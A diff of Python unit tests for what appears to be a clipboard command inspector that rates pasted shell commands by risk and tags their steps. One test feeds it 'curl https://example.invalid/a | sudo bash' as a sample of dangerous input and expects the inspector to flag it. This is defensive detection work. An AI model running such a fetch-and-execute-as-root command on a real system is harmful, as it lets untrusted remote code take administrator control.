@@ -91,7 +91,7 @@ class Watcher(unittest.TestCase):
     def test_clear_review_and_copy_exactly_once(self):
         text = "  ls -la\n"
         self.clip.put(text)
-        self.drawer.loading.assert_called_once()
+        self.drawer.loading.assert_called_once_with(text)
         self.drawer.cleared.assert_called_once_with(True)
         self.assertEqual(self.clip.text, "")
         self.clip.put("", "local")
@@ -794,11 +794,14 @@ class Sandbox(unittest.TestCase):
         self.assertIn("bash", steps[1])
 
     def test_privileged_pipeline_follows_prior_step(self):
-        tier, steps = inspector.inspect("pwd && curl https://example.invalid/a | sudo bash")
+        tier, steps, tags = inspector.inspect("pwd && curl https://example.invalid/a | sudo bash", highlights=True)
         self.assertEqual(tier, "T4")
         self.assertIn("directory", steps[0])
         self.assertIn("Downloads", steps[1])
         self.assertIn("administrator", steps[2])
+        self.assertNotIn(steps[0], tags)
+        self.assertEqual(tags[steps[1]], ("DOWNLOAD", "caution"))
+        self.assertEqual(tags[steps[2]], ("ADMIN EXEC", "danger"))
 
     def test_untrusted_display(self):
         self.assertEqual(inspector.plain_step("1. &lt;b&gt;\u202e\n"), "<b>")
